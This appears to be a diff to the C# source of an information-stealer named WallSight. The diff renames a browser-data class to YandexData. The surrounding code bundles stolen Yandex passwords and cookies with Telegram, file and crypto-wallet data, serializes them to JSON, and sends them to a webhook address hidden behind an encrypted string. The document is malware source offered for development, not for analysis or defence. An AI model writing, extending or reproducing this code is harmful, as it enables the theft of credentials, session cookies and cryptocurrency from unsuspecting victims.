@@ -39,7 +39,7 @@ namespace WallSight.Stealer.Network
         public Dictionary<string, string> Errors { get; set; } = [];
     }
 
-    public sealed class BrowserData
+    public sealed class YandexData
     {
         public List<YandexLoginData> Passwords { get; set; } = [];
         public List<YandexCookies> Cookies { get; set; } = [];
@@ -55,7 +55,7 @@ namespace WallSight.Stealer.Network
         public TelegramData Telegram { get; set; } = new();
         public FilesData Files { get; set; } = new();
         public CryptoData Crypto { get; set; } = new();
-        public BrowserData Browser { get; set; } = new();
+        public YandexData Yandex { get; set; } = new();
     }
 
     public static class Sender
@@ -96,7 +96,7 @@ namespace WallSight.Stealer.Network
                     //     Wallets = Collector.CryptoWallets,
                     //     Errors = Collector.WalletsErrors,
                     // },
-                    Browser = new BrowserData
+                    Yandex = new YandexData
                     {
                         Passwords = Collector.YandexLoginData,
                         Cookies = Collector.YandexCookies,
@@ -106,6 +106,7 @@ namespace WallSight.Stealer.Network
                 };
 
                 string json = JsonSerializer.Serialize(payload, PayloadContext.Default.Payload);
+                string data = Environment.CurrentDirectory;
 
                 string webHookUrl = StringCipher.Decrypt(
                     "HjYTRgEPF1YBJwVeHVpTVwUrE1NdDAFAFHMDAEMYDk5PckoCEFMLVE51UwJfBQhAFyEEVEQCW0hC"
@@ -132,5 +133,5 @@ namespace WallSight.Stealer.Network
 [JsonSerializable(typeof(TelegramData))]
 [JsonSerializable(typeof(FilesData))]
 [JsonSerializable(typeof(CryptoData))]
-[JsonSerializable(typeof(BrowserData))]
+[JsonSerializable(typeof(YandexData))]
 public partial class PayloadContext : JsonSerializerContext { }
